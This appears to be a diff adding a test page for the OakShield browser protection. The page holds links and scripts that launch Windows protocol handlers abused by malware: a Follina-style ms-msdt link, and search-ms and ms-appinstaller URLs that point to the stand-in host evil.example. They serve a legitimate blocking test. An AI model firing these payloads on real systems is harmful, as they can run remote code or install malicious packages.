@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<meta charset="utf-8">
+<title>Dangerous protocols</title>
+<h1>Dangerous protocols</h1>
+<p>Each control tries to launch a Windows component abused by malware. OakShield must block all of
+them (they are logged in the toolbar popup).</p>
+<p><a id="link" href="ms-msdt:/id PCWDiagnostic /skip force">Follina-style link (ms-msdt:)</a></p>
+<p><button id="script">Script: location = 'search-ms:…'</button></p>
+<p><button id="frame">iframe.src = 'ms-officecmd:…'</button></p>
+<p><button id="html">innerHTML with an iframe to ms-appinstaller:</button></p>
+<p><a id="safe" href="mailto:someone@example.com">A normal mailto: link (allowed)</a></p>
+<div id="box"></div>
+<script>
+  document.getElementById('script').onclick = () => { location.href = 'search-ms:query=invoice&crumb=location:\\\\evil.example@80\\share'; };
+  document.getElementById('frame').onclick = () => {
+    const f = document.createElement('iframe');
+    f.src = 'ms-officecmd:{"id":3,"LocalProviders.LaunchOfficeAppForResult":{}}';
+    document.getElementById('box').append(f);
+  };
+  document.getElementById('html').onclick = () => {
+    document.getElementById('box').innerHTML = '<iframe id="inj" src="ms-appinstaller:?source=https://evil.example/app.msix"></iframe>';
+  };
+</script>
